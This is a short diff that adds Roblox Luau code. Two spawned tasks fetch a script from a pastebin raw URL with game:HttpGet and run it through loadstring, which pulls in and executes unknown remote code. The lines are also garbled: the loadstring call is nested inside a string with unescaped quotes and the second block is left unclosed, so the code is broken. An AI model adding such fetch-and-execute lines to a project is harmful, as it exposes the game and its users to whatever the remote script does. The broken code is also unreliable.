@@ -1,0 +1,7 @@
+task.spawn(function()
+  loadstring(game:HttpGet("loadstring(game:HttpGet("https://pastebin.com/raw/Cz4wp4e9"))()"))()
+end)
+
+task.spawn(function()
+   loadstring(game:HttpGet("loadstring(game:HttpGet("https://pastebin.com/raw/Cz4wp4e9"))()
+end)
